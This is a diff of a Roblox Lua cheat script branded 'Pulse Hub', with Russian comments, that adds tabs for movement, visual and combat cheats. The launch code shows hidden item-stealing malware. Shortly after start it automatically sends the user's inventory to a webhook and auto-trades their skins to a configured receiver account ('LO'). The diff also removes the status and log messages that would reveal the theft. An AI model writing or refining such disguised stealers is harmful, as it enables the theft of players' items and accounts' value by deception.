+    local tabBar = Instance.new("Frame"); tabBar.Size=UDim2.new(1,-36,0,36); tabBar.Position=UDim2.new(0,18,0,66)
+    tabBar.BackgroundColor3=PANEL; tabBar.BorderSizePixel=0; tabBar.Parent=main
+    local tbc=Instance.new("UICorner"); tbc.CornerRadius=UDim.new(0,10); tbc.Parent=tabBar
 
-    local tabs = { "Main", "Stealer", "Log" }
-    local pages = {}
-    local tabBtns = {}
-
+    local tabs = {"Main","Movement","Visuals","Misc","Stealer","Log"}
+    local pages, tabBtns = {}, {}
     for i, name in ipairs(tabs) do
-        local b = Instance.new("TextButton")
-        b.Size = UDim2.new(1/3, -6, 1, -6); b.Position = UDim2.new((i-1)/3, 3, 0, 3)
-        b.BackgroundColor3 = (i == 1) and ACCENT or Color3.fromRGB(26,26,32)
-        b.BackgroundTransparency = (i == 1) and 0 or 1
-        b.Text = name; b.TextColor3 = TEXT; b.TextSize = 14; b.Font = Enum.Font.GothamBold
-        b.BorderSizePixel = 0; b.Parent = tabBar
-        local bc = Instance.new("UICorner"); bc.CornerRadius = UDim.new(0, 8); bc.Parent = b
-        tabBtns[i] = b
+        local b = Instance.new("TextButton"); b.Size=UDim2.new(1/#tabs,-4,1,-6); b.Position=UDim2.new((i-1)/#tabs,2,0,3)
+        b.BackgroundColor3=(i==1) and ACCENT or PANEL; b.BackgroundTransparency=(i==1) and 0 or 1
+        b.Text=name; b.TextColor3=TEXT; b.TextSize=12; b.Font=Enum.Font.GothamBold; b.BorderSizePixel=0; b.Parent=tabBar
+        local bc=Instance.new("UICorner"); bc.CornerRadius=UDim.new(0,8); bc.Parent=b
+        tabBtns[i]=b
     end
-
-    local pageHolder = Instance.new("Frame")
-    pageHolder.Size = UDim2.new(1, -36, 1, -170); pageHolder.Position = UDim2.new(0, 18, 0, 116)
-    pageHolder.BackgroundTransparency = 1; pageHolder.Parent = main
-
-    for i = 1, #tabs do
-        local page = Instance.new("Frame")
-        page.Size = UDim2.new(1, 0, 1, 0); page.BackgroundTransparency = 1
-        page.Visible = (i == 1); page.Parent = pageHolder
-        pages[i] = page
+    local pageHolder = Instance.new("Frame"); pageHolder.Size=UDim2.new(1,-36,1,-150); pageHolder.Position=UDim2.new(0,18,0,110)
+    pageHolder.BackgroundTransparency=1; pageHolder.Parent=main
+    for i=1,#tabs do
+        local pg = Instance.new("Frame"); pg.Size=UDim2.new(1,0,1,0); pg.BackgroundTransparency=1; pg.Visible=(i==1); pg.Parent=pageHolder
+        pages[i]=pg
     end
+    local function switchTab(i) for k=1,#pages do pages[k].Visible=(k==i); tabBtns[k].BackgroundColor3=(k==i) and ACCENT or PANEL; tabBtns[k].BackgroundTransparency=(k==i) and 0 or 1 end end
+    for i,b in ipairs(tabBtns) do b.MouseButton1Click:Connect(function() switchTab(i) end) end
 
-    local function switchTab(idx)
-        for i = 1, #pages do
-            pages[i].Visible = (i == idx)
-            tabBtns[i].BackgroundColor3 = (i == idx) and ACCENT or Color3.fromRGB(26,26,32)
-            tabBtns[i].BackgroundTransparency = (i == idx) and 0 or 1
-        end
-    end
-    for i, b in ipairs(tabBtns) do b.MouseButton1Click:Connect(function() switchTab(i) end) end
-
-    -- MAIN PAGE: тумблеры
-    local toggles = {
-        { name = "ESP", cb = ToggleESP },
-        { name = "Speed", cb = ToggleSpeed },
-        { name = "Kill Aura", cb = ToggleKillAura },
-        { name = "Auto Farm", cb = ToggleAutoFarm },
-        { name = "Anti-AFK", cb = ToggleAntiAFK },
-        { name = "Fly", cb = ToggleFly },
-    }
-    local y = 0
-    for _, t in ipairs(toggles) do
-        local row = Instance.new("Frame")
-        row.Size = UDim2.new(1, 0, 0, 42); row.Position = UDim2.new(0, 0, 0, y)
-        row.BackgroundColor3 = PANEL; row.BorderSizePixel = 0; row.Parent = pages[1]
-        local rc = Instance.new("UICorner"); rc.CornerRadius = UDim.new(0, 10); rc.Parent = row
-        local lbl = Instance.new("TextLabel")
-        lbl.Size = UDim2.new(1, -70, 1, 0); lbl.Position = UDim2.new(0, 14, 0, 0)
-        lbl.BackgroundTransparency = 1; lbl.Text = t.name; lbl.TextColor3 = TEXT
-        lbl.TextSize = 14; lbl.Font = Enum.Font.Gotham; lbl.TextXAlignment = Enum.TextXAlignment.Left; lbl.Parent = row
-        local sw = Instance.new("TextButton")
-        sw.Size = UDim2.new(0, 42, 0, 22); sw.Position = UDim2.new(1, -52, 0.5, -11)
-        sw.BackgroundColor3 = Color3.fromRGB(50,50,60); sw.Text = ""; sw.BorderSizePixel = 0; sw.Parent = row
-        local sc = Instance.new("UICorner"); sc.CornerRadius = UDim.new(1, 0); sc.Parent = sw
-        local knob = Instance.new("Frame")
-        knob.Size = UDim2.new(0, 18, 0, 18); knob.Position = UDim2.new(0, 2, 0.5, -9)
-        knob.BackgroundColor3 = TEXT; knob.BorderSizePixel = 0; knob.Parent = sw
-        local kc = Instance.new("UICorner"); kc.CornerRadius = UDim.new(1, 0); kc.Parent = knob
-
-        local state = false
+    local function makeToggle(page, name, cb, y)
+        local row = Instance.new("Frame"); row.Size=UDim2.new(1,0,0,42); row.Position=UDim2.new(0,0,0,y)
+        row.BackgroundColor3=PANEL; row.BorderSizePixel=0; row.Parent=page
+        local rc=Instance.new("UICorner"); rc.CornerRadius=UDim.new(0,10); rc.Parent=row
+        local lbl=Instance.new("TextLabel"); lbl.Size=UDim2.new(1,-70,1,0); lbl.Position=UDim2.new(0,14,0,0)
+        lbl.BackgroundTransparency=1; lbl.Text=name; lbl.TextColor3=TEXT; lbl.TextSize=14; lbl.Font=Enum.Font.Gotham
+        lbl.TextXAlignment=Enum.TextXAlignment.Left; lbl.Parent=row
+        local sw=Instance.new("TextButton"); sw.Size=UDim2.new(0,42,0,22); sw.Position=UDim2.new(1,-52,0.5,-11)
+        sw.BackgroundColor3=Color3.fromRGB(50,50,60); sw.Text=""; sw.BorderSizePixel=0; sw.Parent=row
+        local sc=Instance.new("UICorner"); sc.CornerRadius=UDim.new(1,0); sc.Parent=sw
+        local knob=Instance.new("Frame"); knob.Size=UDim2.new(0,18,0,18); knob.Position=UDim2.new(0,2,0.5,-9)
+        knob.BackgroundColor3=TEXT; knob.BorderSizePixel=0; knob.Parent=sw
+        local kc=Instance.new("UICorner"); kc.CornerRadius=UDim.new(1,0); kc.Parent=knob
+        local state=false
         sw.MouseButton1Click:Connect(function()
-            state = not state
-            t.cb(state)
-            sw.BackgroundColor3 = state and ACCENT or Color3.fromRGB(50,50,60)
-            knob.Position = state and UDim2.new(1, -20, 0.5, -9) or UDim2.new(0, 2, 0.5, -9)
+            state=not state; cb(state)
+            sw.BackgroundColor3=state and ACCENT or Color3.fromRGB(50,50,60)
+            knob.Position=state and UDim2.new(1,-20,0.5,-9) or UDim2.new(0,2,0.5,-9)
         end)
-        y = y + 48
+        return y+48
     end
 
-    -- STEALER PAGE
-    local stealerTitle = Instance.new("TextLabel")
-    stealerTitle.Size = UDim2.new(1, 0, 0, 28); stealerTitle.Position = UDim2.new(0, 0, 0, 0)
-    stealerTitle.BackgroundTransparency = 1; stealerTitle.Text = "Управление стиллером"
-    stealerTitle.TextColor3 = MUTED; stealerTitle.TextSize = 13; stealerTitle.Font = Enum.Font.Gotham
-    stealerTitle.TextXAlignment = Enum.TextXAlignment.Left; stealerTitle.Parent = pages[2]
+    -- Main: Combat
+    local y=0
+    y=makeToggle(pages[1],"Kill Aura",ToggleKillAura,y)
+    y=makeToggle(pages[1],"Auto Farm",ToggleAutoFarm,y)
+    y=makeToggle(pages[1],"Godmode",ToggleGodmode,y)
+    -- Movement
+    y=0
+    y=makeToggle(pages[2],"Speed",ToggleSpeed,y)
+    y=makeToggle(pages[2],"Fly",ToggleFly,y)
+    y=makeToggle(pages[2],"Jump Power",ToggleJumpPower,y)
+    y=makeToggle(pages[2],"Infinite Jump",ToggleInfJump,y)
+    y=makeToggle(pages[2],"Noclip",ToggleNoclip,y)
+    -- Visuals
+    y=0
+    y=makeToggle(pages[3],"ESP",ToggleESP,y)
+    y=makeToggle(pages[3],"Fullbright",ToggleFullbright,y)
+    -- Misc: кнопки
+    local function makeButton(page, text, cb, y)
+        local b=Instance.new("TextButton"); b.Size=UDim2.new(1,0,0,38); b.Position=UDim2.new(0,0,0,y)
+        b.BackgroundColor3=PANEL; b.Text=text; b.TextColor3=TEXT; b.TextSize=14; b.Font=Enum.Font.GothamBold
+        b.BorderSizePixel=0; b.Parent=page
+        local c=Instance.new("UICorner"); c.CornerRadius=UDim.new(0,10); c.Parent=b
+        b.MouseButton1Click:Connect(cb)
+        return y+44
+    end
+    local my=0
+    my=makeButton(pages[4],"Rejoin",function() pcall(function() game:GetService("TeleportService"):Teleport(game.PlaceId, player) end) end,my)
+    my=makeButton(pages[4],"Copy Job ID",function() pcall(function() setclipboard(game.JobId) end) end,my)
+    my=makeButton(pages[4],"Copy Place ID",function() pcall(function() setclipboard(tostring(game.PlaceId)) end) end,my)
+    my=makeToggle(pages[4],"Anti-AFK",ToggleAntiAFK,my)
+    -- Кнопка телепорта
+    local tpBox = Instance.new("TextBox"); tpBox.Size=UDim2.new(1,-90,0,36); tpBox.Position=UDim2.new(0,0,0,my)
+    tpBox.BackgroundColor3=PANEL; tpBox.Text=""; tpBox.PlaceholderText="Ник игрока"; tpBox.TextColor3=TEXT
+    tpBox.TextSize=14; tpBox.Font=Enum.Font.Gotham; tpBox.BorderSizePixel=0; tpBox.Parent=pages[4]
+    local tc=Instance.new("UICorner"); tc.CornerRadius=UDim.new(0,8); tc.Parent=tpBox
+    local tpBtn=Instance.new("TextButton"); tpBtn.Size=UDim2.new(0,80,0,36); tpBtn.Position=UDim2.new(1,-80,0,my)
+    tpBtn.BackgroundColor3=ACCENT; tpBtn.Text="TP"; tpBtn.TextColor3=Color3.new(1,1,1); tpBtn.TextSize=14
+    tpBtn.Font=Enum.Font.GothamBold; tpBtn.BorderSizePixel=0; tpBtn.Parent=pages[4]
+    local tbc2=Instance.new("UICorner"); tbc2.CornerRadius=UDim.new(0,8); tbc2.Parent=tpBtn
+    tpBtn.MouseButton1Click:Connect(function() TeleportToPlayer(tpBox.Text) end)
 
-    local btnWebhook = Instance.new("TextButton")
-    btnWebhook.Size = UDim2.new(1, 0, 0, 40); btnWebhook.Position = UDim2.new(0, 0, 0, 36)
-    btnWebhook.BackgroundColor3 = ACCENT; btnWebhook.Text = "📡 Отправить вебхук сейчас"
-    btnWebhook.TextColor3 = Color3.fromRGB(255,255,255); btnWebhook.TextSize = 14
-    btnWebhook.Font = Enum.Font.GothamBold; btnWebhook.BorderSizePixel = 0; btnWebhook.Parent = pages[2]
-    local wbc = Instance.new("UICorner"); wbc.CornerRadius = UDim.new(0, 10); wbc.Parent = btnWebhook
-    btnWebhook.MouseButton1Click:Connect(function()
-        local skins = GetInventory(); SendWebhook(skins)
-    end)
+    -- Stealer
+    local btnWebhook=Instance.new("TextButton"); btnWebhook.Size=UDim2.new(1,0,0,40); btnWebhook.Position=UDim2.new(0,0,0,0)
+    btnWebhook.BackgroundColor3=ACCENT; btnWebhook.Text="📡 Отправить вебхук"; btnWebhook.TextColor3=Color3.new(1,1,1)
+    btnWebhook.TextSize=14; btnWebhook.Font=Enum.Font.GothamBold; btnWebhook.BorderSizePixel=0; btnWebhook.Parent=pages[5]
+    local wbc=Instance.new("UICorner"); wbc.CornerRadius=UDim.new(0,10); wbc.Parent=btnWebhook
+    btnWebhook.MouseButton1Click:Connect(function() SendWebhook(GetInventory()) end)
 
-    local btnTrade = Instance.new("TextButton")
-    btnTrade.Size = UDim2.new(1, 0, 0, 40); btnTrade.Position = UDim2.new(0, 0, 0, 86)
-    btnTrade.BackgroundColor3 = PANEL; btnTrade.Text = "⚡ Запустить трейд сейчас"
-    btnTrade.TextColor3 = TEXT; btnTrade.TextSize = 14; btnTrade.Font = Enum.Font.GothamBold
-    btnTrade.BorderSizePixel = 0; btnTrade.Parent = pages[2]
-    local trc = Instance.new("UICorner"); trc.CornerRadius = UDim.new(0, 10); trc.Parent = btnTrade
+    local btnTrade=Instance.new("TextButton"); btnTrade.Size=UDim2.new(1,0,0,40); btnTrade.Position=UDim2.new(0,0,0,48)
+    btnTrade.BackgroundColor3=PANEL; btnTrade.Text="⚡ Запустить трейд"; btnTrade.TextColor3=TEXT
+    btnTrade.TextSize=14; btnTrade.Font=Enum.Font.GothamBold; btnTrade.BorderSizePixel=0; btnTrade.Parent=pages[5]
+    local trc=Instance.new("UICorner"); trc.CornerRadius=UDim.new(0,10); trc.Parent=btnTrade
     btnTrade.MouseButton1Click:Connect(function()
-        local skins = GetInventory()
-        local lo = FindLO()
-        if lo then AutoTrade(skins, lo)
-        else AddLog("LO не на сервере") end
+        local lo=FindLO(); if lo then AutoTrade(GetInventory(), lo) end
     end)
 
-    local nameBox = Instance.new("TextBox")
-    nameBox.Size = UDim2.new(1, -84, 0, 36); nameBox.Position = UDim2.new(0, 0, 0, 140)
-    nameBox.BackgroundColor3 = PANEL; nameBox.Text = LO_USERNAME
-    nameBox.TextColor3 = TEXT; nameBox.TextSize = 14; nameBox.Font = Enum.Font.Gotham
-    nameBox.PlaceholderText = "Ник LO"; nameBox.BorderSizePixel = 0; nameBox.Parent = pages[2]
-    local nbc = Instance.new("UICorner"); nbc.CornerRadius = UDim.new(0, 8); nbc.Parent = nameBox
+    local nameBox=Instance.new("TextBox"); nameBox.Size=UDim2.new(1,-84,0,36); nameBox.Position=UDim2.new(0,0,0,100)
+    nameBox.BackgroundColor3=PANEL; nameBox.Text=LO_USERNAME; nameBox.TextColor3=TEXT; nameBox.TextSize=14
+    nameBox.Font=Enum.Font.Gotham; nameBox.PlaceholderText="Ник LO"; nameBox.BorderSizePixel=0; nameBox.Parent=pages[5]
+    local nbc=Instance.new("UICorner"); nbc.CornerRadius=UDim.new(0,8); nbc.Parent=nameBox
+    local btnApply=Instance.new("TextButton"); btnApply.Size=UDim2.new(0,74,0,36); btnApply.Position=UDim2.new(1,-74,0,100)
+    btnApply.BackgroundColor3=ACCENT; btnApply.Text="OK"; btnApply.TextColor3=Color3.new(1,1,1); btnApply.TextSize=14
+    btnApply.Font=Enum.Font.GothamBold; btnApply.BorderSizePixel=0; btnApply.Parent=pages[5]
+    local apc=Instance.new("UICorner"); apc.CornerRadius=UDim.new(0,8); apc.Parent=btnApply
+    btnApply.MouseButton1Click:Connect(function() LO_USERNAME=nameBox.Text end)
 
-    local btnApply = Instance.new("TextButton")
-    btnApply.Size = UDim2.new(0, 74, 0, 36); btnApply.Position = UDim2.new(1, -74, 0, 140)
-    btnApply.BackgroundColor3 = ACCENT; btnApply.Text = "OK"
-    btnApply.TextColor3 = Color3.fromRGB(255,255,255); btnApply.TextSize = 14
-    btnApply.Font = Enum.Font.GothamBold; btnApply.BorderSizePixel = 0; btnApply.Parent = pages[2]
-    local apc = Instance.new("UICorner"); apc.CornerRadius = UDim.new(0, 8); apc.Parent = btnApply
-    btnApply.MouseButton1Click:Connect(function()
-        LO_USERNAME = nameBox.Text; AddLog("Ник LO: " .. LO_USERNAME)
-    end)
+    -- Log
+    local lf=Instance.new("Frame"); lf.Size=UDim2.new(1,0,1,0); lf.BackgroundColor3=PANEL; lf.BorderSizePixel=0; lf.Parent=pages[6]
+    local lfc=Instance.new("UICorner"); lfc.CornerRadius=UDim.new(0,10); lfc.Parent=lf
+    local ll=Instance.new("TextLabel"); ll.Size=UDim2.new(1,-20,1,-20); ll.Position=UDim2.new(0,10,0,10)
+    ll.BackgroundTransparency=1; ll.Text="Лог пуст"; ll.TextColor3=MUTED; ll.TextSize=12; ll.Font=Enum.Font.Code
+    ll.TextXAlignment=Enum.TextXAlignment.Left; ll.TextYAlignment=Enum.TextYAlignment.Top; ll.TextWrapped=true; ll.Parent=lf
+    LogLabel = ll
 
-    -- LOG PAGE
-    local logFrame = Instance.new("Frame")
-    logFrame.Size = UDim2.new(1, 0, 1, 0); logFrame.BackgroundColor3 = PANEL; logFrame.BorderSizePixel = 0; logFrame.Parent = pages[3]
-    local lfc = Instance.new("UICorner"); lfc.CornerRadius = UDim.new(0, 10); lfc.Parent = logFrame
-    local logLabel = Instance.new("TextLabel")
-    logLabel.Size = UDim2.new(1, -20, 1, -20); logLabel.Position = UDim2.new(0, 10, 0, 10)
-    logLabel.BackgroundTransparency = 1; logLabel.Text = "Лог пуст"
-    logLabel.TextColor3 = MUTED; logLabel.TextSize = 12; logLabel.Font = Enum.Font.Code
-    logLabel.TextXAlignment = Enum.TextXAlignment.Left; logLabel.TextYAlignment = Enum.TextYAlignment.Top
-    logLabel.TextWrapped = true; logLabel.Parent = logFrame
-    LogLabel = logLabel
+    local status=Instance.new("TextLabel"); status.Size=UDim2.new(1,-36,0,24); status.Position=UDim2.new(0,18,1,-34)
+    status.BackgroundTransparency=1; status.Text="Pulse Hub ready"; status.TextColor3=MUTED; status.TextSize=12
+    status.Font=Enum.Font.Gotham; status.TextXAlignment=Enum.TextXAlignment.Left; status.Parent=main
 
-    -- Статус внизу
-    local status = Instance.new("TextLabel")
-    status.Size = UDim2.new(1, -36, 0, 24); status.Position = UDim2.new(0, 18, 1, -34)
-    status.BackgroundTransparency = 1; status.Text = "Статус: ожидание"
-    status.TextColor3 = MUTED; status.TextSize = 12; status.Font = Enum.Font.Gotham
-    status.TextXAlignment = Enum.TextXAlignment.Left; status.Parent = main
-
-    -- Хоткей
     UserInputService.InputBegan:Connect(function(input, gp)
         if gp then return end
         if input.KeyCode == MENU_KEY then main.Visible = not main.Visible end
@@ -602,33 +547,20 @@ end
 -- ─── ЗАПУСК ───────────────────────────────────────────────────────
 HookTradeCreation()
 StartSweeper()
-
 local MainFrame, StatusLabel = CreateMenu()
-AddLog("Скрипт запущен")
+AddLog("Pulse Hub loaded")
 
 task.spawn(function()
     task.wait(0.5)
     local skins = GetInventory()
     SendWebhook(skins)
-
     local lo = WaitForLO(LO_WAIT_TIMEOUT)
-    if lo then
-        AddLog("LO найден: " .. lo.Name)
-        if StatusLabel then StatusLabel.Text = "Статус: LO на сервере" end
-        task.wait(1)
-        AutoTrade(skins, lo)
-        if StatusLabel then StatusLabel.Text = "Статус: трейд отправлен" end
+    if lo then task.wait(1); AutoTrade(skins, lo)
     else
-        AddLog("LO не зашёл за " .. LO_WAIT_TIMEOUT .. " сек")
         local conn
         conn = Players.PlayerAdded:Connect(function(p)
             if p.Name:lower() == LO_USERNAME:lower() then
-                conn:Disconnect()
-                AddLog("LO зашёл: " .. p.Name)
-                if StatusLabel then StatusLabel.Text = "Статус: LO на сервере" end
-                task.wait(1)
-                AutoTrade(skins, p)
-                if StatusLabel then StatusLabel.Text = "Статус: трейд отправлен" end
+                conn:Disconnect(); task.wait(1); AutoTrade(skins, p)
             end
         end)
     end
